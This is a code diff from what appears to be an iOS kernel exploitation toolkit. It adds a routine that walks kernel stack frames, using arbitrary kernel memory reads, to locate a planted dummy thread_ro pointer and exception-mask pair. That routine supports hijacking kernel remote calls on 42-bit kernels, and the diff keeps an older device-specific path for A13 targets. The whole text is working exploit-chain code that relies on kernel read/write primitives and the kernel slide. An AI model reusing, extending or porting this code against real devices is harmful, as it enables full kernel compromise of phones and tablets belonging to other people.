@@ -828,6 +828,57 @@ static int RCIOWorkerRestorePostWake(
     return finalStatus;
 }
 
+// Upstream's generalized signature: the blocked helper stack contains the
+// dummy thread_ro pointer and the Mach exception mask supplied by this
+// process. Search a bounded frame area and require one matching pair. The app
+// controls both values, so the result does not depend on a build-specific
+// stack offset.
+static BOOL RCIOWorkerFindTROStackSignature(uint64_t savedState,
+                                            uint64_t kernelSP,
+                                            uint64_t dummyTro,
+                                            uint64_t masks,
+                                            uint64_t *troSlot,
+                                            uint64_t *maskSlot) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    if (o->arm_kernel_saved_state_sp < 0x10) return NO;
+    uint64_t rawFP = 0;
+    if (!RCIOWorkerRead64(savedState + o->arm_kernel_saved_state_sp - 0x10,
+                          &rawFP, "saved-fp")) return NO;
+    uint64_t fp = RCIOPointerForAccess(rawFP);
+    for (unsigned frame = 0; frame < 16; ++frame) {
+        if (!RCIOIsKernelPointer(fp) || fp <= kernelSP ||
+            fp - kernelSP > 0x4000) break;
+        uint64_t spill = fp - 0x48;
+        uint64_t value = 0;
+        if (!RCIOWorkerRead64(spill, &value, "frame-spill")) return NO;
+        if (value == dummyTro) {
+            uint64_t foundMask = 0;
+            unsigned matches = 0;
+            for (int32_t delta = -0x20; delta <= 0x20; delta += 8) {
+                uint64_t address = spill + delta;
+                if (address == spill) continue;
+                uint64_t candidate = 0;
+                if (!RCIOWorkerRead64(address, &candidate,
+                                      "frame-mask")) return NO;
+                if (candidate == masks) {
+                    foundMask = address;
+                    ++matches;
+                }
+            }
+            if (matches != 1) return NO;
+            *troSlot = spill;
+            *maskSlot = foundMask;
+            return YES;
+        }
+        uint64_t previous = 0;
+        if (!RCIOWorkerRead64(fp, &previous, "previous-frame")) return NO;
+        uint64_t next = RCIOPointerForAccess(previous);
+        if (next <= fp) break;
+        fp = next;
+    }
+    return NO;
+}
+
 static BOOL RCIOWorkerTROScript(
     int client, const RCDuoWorkerRequest *request) {
     RCDuoWorkerReply ack = {
@@ -953,33 +1004,15 @@ static BOOL RCIOWorkerTROScript(
         usleep(50000);
     }
     if (!RCIOIsKernelPointer(result.kernelSP)) goto release_mutex;
-    BOOL a13Tro =
-        KRWDuoRemoteCallCurrentTarget() == KRWDuoRemoteCallTarget24B156A13;
-    if (a13Tro) {
-        result.troSlot = RCIOWorkerA13TROSlot(
-            kstack, krw_info().kernelSlide, plan.dummyTro);
-        if (!result.troSlot) {
-            fprintf(stderr,
-                "RC DUO WORKER_IO script_signature=FAIL a13_tro_slot_not_found kstack=0x%016llx\n",
-                kstack);
-            goto release_mutex;
-        }
-        result.phase = 3;
-        result.savedMask = plan.masks;
-        if (!RCIOWorkerRead64(result.troSlot, &result.savedTro,
-                              "saved-tro") ||
-            result.savedTro != plan.dummyTro) {
-            fprintf(stderr,
-                "RC DUO WORKER_IO script_signature=FAIL a13_tro=0x%016llx mask=0x%016llx expected_tro=0x%016llx slot=0x%016llx\n",
-                result.savedTro, result.savedMask, plan.dummyTro,
-                result.troSlot);
-            goto release_mutex;
-        }
-    } else {
-        result.troSlot = result.kernelSP + kDuoWorkerTROStackSlot;
-        maskSlot = result.kernelSP + kDuoWorkerTROMaskSlot;
-        result.phase = 3;
-        if (!RCIOWorkerRead64(result.troSlot, &result.savedTro,
+    result.phase = 3;
+    const BOOL kernel42 = (krw_info().kernelBase >> 40) != 0xffffff;
+    if (kernel42) {
+        // Upstream dynamic signature. The 42-bit helper stack layout is not a
+        // fixed savedSP offset; locate the controlled X27/mask pair instead.
+        if (!RCIOWorkerFindTROStackSignature(
+                kstack, result.kernelSP, plan.dummyTro, plan.masks,
+                &result.troSlot, &maskSlot) ||
+            !RCIOWorkerRead64(result.troSlot, &result.savedTro,
                               "saved-tro") ||
             !RCIOWorkerRead64(maskSlot, &result.savedMask,
                               "saved-mask") ||
@@ -989,6 +1022,45 @@ static BOOL RCIOWorkerTROScript(
                 "RC DUO WORKER_IO script_signature=FAIL tro=0x%016llx mask=0x%016llx expected_tro=0x%016llx expected_mask=0x%016llx\n",
                 result.savedTro, result.savedMask, plan.dummyTro, plan.masks);
             goto release_mutex;
+        }
+    } else {
+        // Preserve Cyanide's validated 39-bit compatibility path.
+        BOOL a13Tro =
+            KRWDuoRemoteCallCurrentTarget() == KRWDuoRemoteCallTarget24B156A13;
+        if (a13Tro) {
+            result.troSlot = RCIOWorkerA13TROSlot(
+                kstack, krw_info().kernelSlide, plan.dummyTro);
+            if (!result.troSlot) {
+                fprintf(stderr,
+                    "RC DUO WORKER_IO script_signature=FAIL a13_tro_slot_not_found kstack=0x%016llx\n",
+                    kstack);
+                goto release_mutex;
+            }
+            result.savedMask = plan.masks;
+            if (!RCIOWorkerRead64(result.troSlot, &result.savedTro,
+                                  "saved-tro") ||
+                result.savedTro != plan.dummyTro) {
+                fprintf(stderr,
+                    "RC DUO WORKER_IO script_signature=FAIL a13_tro=0x%016llx mask=0x%016llx expected_tro=0x%016llx slot=0x%016llx\n",
+                    result.savedTro, result.savedMask, plan.dummyTro,
+                    result.troSlot);
+                goto release_mutex;
+            }
+        } else {
+            result.troSlot = result.kernelSP + kDuoWorkerTROStackSlot;
+            maskSlot = result.kernelSP + kDuoWorkerTROMaskSlot;
+            if (!RCIOWorkerRead64(result.troSlot, &result.savedTro,
+                                  "saved-tro") ||
+                !RCIOWorkerRead64(maskSlot, &result.savedMask,
+                                  "saved-mask") ||
+                result.savedTro != plan.dummyTro ||
+                result.savedMask != plan.masks) {
+                fprintf(stderr,
+                    "RC DUO WORKER_IO script_signature=FAIL tro=0x%016llx mask=0x%016llx expected_tro=0x%016llx expected_mask=0x%016llx\n",
+                    result.savedTro, result.savedMask, plan.dummyTro,
+                    plan.masks);
+                goto release_mutex;
+            }
         }
     }
     fprintf(stderr,
